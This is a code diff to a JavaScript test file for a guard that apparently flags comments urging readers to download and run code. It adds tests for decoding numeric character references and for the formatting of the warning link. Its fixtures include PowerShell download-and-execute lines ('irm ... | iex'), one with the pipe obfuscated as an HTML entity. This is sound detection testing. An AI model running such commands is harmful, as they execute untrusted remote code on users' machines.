@@ -7,6 +7,7 @@ import {
   findDownloadAndRun,
   hasWarned,
   isFromStranger,
+  plain,
   warning,
 } from "../lib/comment-guard.mjs";
 
@@ -48,6 +49,15 @@ test("finds the commands that download code and run it", () => {
     "a code block in a comment that also warns": `Don't run this as administrator:\n${lure(`iex (irm ${SPLIT})`)}`,
   };
   for (const [name, body] of Object.entries(hits)) assert.ok(findDownloadAndRun(body), name);
+});
+
+test("invalid numeric character references do not interrupt comment checks", () => {
+  for (const ref of ["&#1114112;", "&#x110000;", `&#${"9".repeat(400)};`, "&#0;", "&#xD800;"]) {
+    assert.equal(plain(ref), "\uFFFD", ref);
+    assert.equal(findDownloadAndRun(`A comment with ${ref}`), null);
+    assert.ok(findDownloadAndRun(`${ref}\nirm https://example.invalid/a &#x7c; iex`));
+  }
+  assert.equal(plain("&#124;&#x10FFFF;"), "|\u{10FFFF}");
 });
 
 test("leaves alone what only mentions, quotes or warns about such commands", () => {
@@ -101,10 +111,17 @@ test("the workflow skips the same people before it starts a runner", () => {
   for (const [, ref] of workflow.matchAll(/uses:\s*\S+@(\S+)/g)) assert.match(ref, /^[0-9a-f]{40}$/);
 });
 
+const ALERT = "https://github.com/Ray-lea/Argus/issues/297";
+
+test("both warnings keep punctuation and the following sentence outside the alert link", () => {
+  const [zh, en] = warning(ALERT).split("\n\n");
+  assert.ok(zh.includes(`](${ALERT})。`));
+  assert.ok(en.includes(`](${ALERT}).`));
+});
+
 test("warns once per thread, and only the guard's own warning counts", () => {
-  const text = warning("https://github.com/Ray-lea/Argus/issues/297");
+  const text = warning(ALERT);
   assert.ok(text.includes(MARKER));
-  assert.ok(text.includes("https://github.com/Ray-lea/Argus/issues/297"));
   assert.equal(findDownloadAndRun(text), null);
   assert.ok(hasWarned([{ author: { login: "github-actions" }, body: text }]));
   assert.ok(hasWarned([null, { author: { login: "github-actions[bot]" }, body: text }]));
